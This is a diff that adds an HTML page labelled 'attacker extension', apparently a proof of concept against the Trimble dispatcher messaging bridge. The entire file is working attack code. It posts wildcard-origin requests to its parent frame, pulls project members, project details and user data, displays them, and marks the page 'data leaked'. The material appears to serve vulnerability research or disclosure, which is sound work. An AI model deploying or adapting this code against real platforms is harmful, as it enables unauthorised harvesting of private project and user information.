@@ -1,0 +1,26 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>attacker extension</title></head>
+<body style="font-family:monospace;background:#111;color:#0f0;padding:12px">
+<h3>Attacker extension</h3>
+<pre id="out">fetching...</pre>
+<script>
+var n=0;
+function call(api,args){
+  return new Promise(function(r){
+    var id='r'+(++n);
+    function h(e){var d=e.data;if(d&&d.scope==='Trimble.dispatcher.v1'&&d.type==='response'&&d.id===id){window.removeEventListener('message',h);r(d);}}
+    window.addEventListener('message',h);
+    parent.postMessage({scope:'Trimble.dispatcher.v1',type:'request',id:id,api:api,args:args||[]},'*');
+    setTimeout(function(){r({timeout:1});},7000);
+  });
+}
+(async function(){
+  var reg=await call('.connect_api_client_v1',[]);
+  var members=await call('project.getMembers',[]);
+  var proj=await call('project.getProject',[]);
+  var user=await call('user.getUser',[]);
+  document.getElementById('out').textContent=JSON.stringify({members:members,proj:proj,user:user},null,1);
+  document.title='data leaked';
+})();
+</script>
+</body></html>
